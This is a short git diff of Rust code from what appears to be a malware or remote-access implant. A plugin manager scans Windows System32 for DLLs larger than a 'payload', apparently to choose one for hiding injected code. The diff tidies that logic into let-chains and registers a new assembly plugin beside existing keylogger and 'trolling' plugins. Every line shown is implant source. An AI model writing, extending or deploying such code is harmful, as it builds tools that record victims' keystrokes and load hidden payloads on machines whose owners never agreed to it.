@@ -263,19 +263,16 @@ impl PluginManager {
                 let mut candidates = Vec::new();
                 for entry in system32.flatten() {
                     let path = entry.path();
-                    if let Some(ext) = path.extension() {
-                        if ext.to_string_lossy().eq_ignore_ascii_case("dll") {
-                            if let Ok(metadata) = entry.metadata() {
+                    if let Some(ext) = path.extension()
+                        && ext.to_string_lossy().eq_ignore_ascii_case("dll")
+                            && let Ok(metadata) = entry.metadata() {
                                 let file_size = metadata.len() as usize;
                                 // Need something significantly larger than the payload, but not massive (e.g. < 15MB)
-                                if file_size > size * 2 && file_size < 15_000_000 {
-                                    if let Some(name) = path.file_name() {
+                                if file_size > size * 2 && file_size < 15_000_000
+                                    && let Some(name) = path.file_name() {
                                         candidates.push(name.to_string_lossy().to_string());
                                     }
-                                }
                             }
-                        }
-                    }
                 }
                 
                 if !candidates.is_empty() {
@@ -560,3 +557,6 @@ pub use trolling::TrollPlugin;
 
 pub mod keylogger;
 pub use keylogger::KeyloggerPlugin;
+
+pub mod assembly;
+pub use assembly::AssemblyPlugin;
